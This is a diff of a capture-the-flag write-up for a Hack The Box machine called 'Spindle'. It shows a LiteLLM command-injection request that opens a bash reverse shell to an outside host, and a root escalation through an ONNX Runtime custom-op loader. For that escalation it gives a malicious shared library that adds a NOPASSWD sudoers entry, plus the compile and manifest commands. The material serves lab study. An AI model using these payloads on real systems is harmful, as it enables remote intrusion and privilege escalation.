@@ -2,12 +2,12 @@
 title: "Spindle"
 platform: "HTB"
 difficulty: "Easy"
-summary: "A Langflow RCE (CVE-2026-9198) gives a shell in a container, and a LiteLLM 1.83.3 command injection through its MCP connection-test endpoint (CVE-2026-42271) escapes to the host; root is still in progress."
 tags: []
 order: 9
 draft: true
+pending: true
 autosync: true
-sourceHash: "e300464c54644558"
+sourceHash: "aae153e383b15fbd"
 ---
 
 ## User Flag
@@ -38,7 +38,7 @@ sourceHash: "e300464c54644558"
 curl -s -X POST http://172.17.0.1:4000/mcp-rest/test/connection \
   -H "Authorization: Bearer sk-fba04132aa321ee4ad92ede1cdbeda54009a90cc3f71c872" \
   -H "Content-Type: application/json" \
-  -d '{"transport":"stdio","command":"/bin/bash","args":["-c","bash -i >& /dev/tcp/10.10.14.5/443 0>&1"]}'
+  -d '{"transport":"stdio","command":"/bin/bash","args":["-c","bash -i >& /dev/tcp/10.10.16.245/443 0>&1"]}'
 ```
 - start up a listener and bingo! we have escaped
 - ![image](./img-10.png)
@@ -57,5 +57,97 @@ curl -s -X POST http://172.17.0.1:4000/mcp-rest/test/connection \
     - ![image](./img-14.png)
 - What a CVE heavy box!
 - Let's see if we can be root using this
-- It is... incredibly difficult, no PoC is available now, and will an easy box really ask for this?
--
+- It is... incredibly difficult (heap overflow), no PoC is available now, and will an easy box really ask for this?
+- Let's think... ML models are not passive data, they're executable. Loading or running an attacker-controlled model can execute arbitrary code in the process that loads it. ONNX specifically can do this through custom operators
+- ![image](./img-15.png)
+- If we check out the script for loading models at `/opt/spindle/model_loader/load_model.py`
+```python
+#!/usr/bin/env python3
+import json
+import os
+from pathlib import Path
+
+import numpy as np
+import onnxruntime as ort
+
+MODEL_ROOT = Path(os.environ.get("SPINDLE_MODEL_ROOT", "/var/lib/spindle/models")).resolve()
+PACKAGE = (MODEL_ROOT / "current").resolve()
+MANIFEST = PACKAGE / "manifest.json"
+
+
+def inside(path):
+    return path == PACKAGE or PACKAGE in path.parents
+
+
+def main():
+    manifest = json.loads(MANIFEST.read_text())
+    if manifest.get("format") != "onnx":
+        raise SystemExit("unsupported model format")
+
+    model_path = (PACKAGE / manifest["model"]).resolve()
+    if not inside(model_path):
+        raise SystemExit("model path escapes package")
+
+    options = ort.SessionOptions()
+    options.intra_op_num_threads = 1
+    options.inter_op_num_threads = 1
+    options.graph_optimization_level = ort.GraphOptimizationLevel.ORT_ENABLE_ALL
+
+    for relative in manifest.get("custom_ops", []):
+        library = (PACKAGE / relative).resolve()
+        if not inside(library):
+            raise SystemExit("custom op path escapes package")
+        options.register_custom_ops_library(str(library))
+
+    session = ort.InferenceSession(
+        str(model_path),
+        sess_options=options,
+        providers=["CPUExecutionProvider"],
+    )
+    feeds = {}
+    for item in session.get_inputs():
+        values = manifest.get("inputs", {}).get(item.name)
+        if values is None:
+            raise SystemExit(f"missing model input: {item.name}")
+        feeds[item.name] = np.asarray(values, dtype=np.int64)
+
+    outputs = session.run(None, feeds)
+    logits = outputs[0]
+    print(
+        f"[+] model={manifest.get('name')} inputs={sorted(feeds)} "
+        f"shape={tuple(logits.shape)} argmax={int(logits[0, -1].argmax())}"
+    )
+
+
+if __name__ == "__main__":
+    main()
+```
+- We can see that at lines 32, `register_custom_ops_library()` makes ONNX Runtime `dlopen()` that shared library -> run arbitrary code , and due to package dir is `drwxrwx--- litellm litellm`, we own it and can write in there including the `manifest.json` -> library injection PE?
+- The loader reads `manifest.json` and, for each `custom_ops` entry, calls `register_custom_ops_library()`, which is just `dlopen()` under the hood. So i wrote a `.so` with a constructor, listed it in the manifest, and when the root loader reloaded the package it `dlopen`'d the library and ran code as root.
+
+
+
+```python
+for relative in manifest.get("custom_ops", []):
+    library = (PACKAGE / relative).resolve()
+    if not inside(library):
+        raise SystemExit("custom op path escapes package")
+    options.register_custom_ops_library(str(library))
+```
+
+- Let's write our evil code that uses the sudoers route, not the rootbash because sometimes suid breaks
+```c
+#include <stdlib.h>
+__attribute__((constructor))
+void boom(void) {
+    system("echo 'litellm ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers.d/pwn && chmod 440 /etc/sudoers.d/pwn");
+} // user litellm, on ALL hosts, may run commands as (ALL) users, with NOPASSWD (no password prompt), for ALL commands
+```
+- `gcc -shared -fPIC -o evil.so evil.c` compile it (`-fPIC` makes the code position-independent (required, since a library gets mapped at whatever address is free, and `-shared` let's evil.so not become an executable)
+- Dropping it into the package and manifest it:
+    - `cp evil.so /var/lib/spindle/models/current/`
+    - `cd /var/lib/spindle/models/current`
+    - `python3 -c "import json;m=json.load(open('manifest.json'));m['custom_ops']=['evil.so'];json.dump(m,open('manifest.json','w'))"`
+    - `sudo -i` and we are root.
+
+- ![image](./img-16.png)
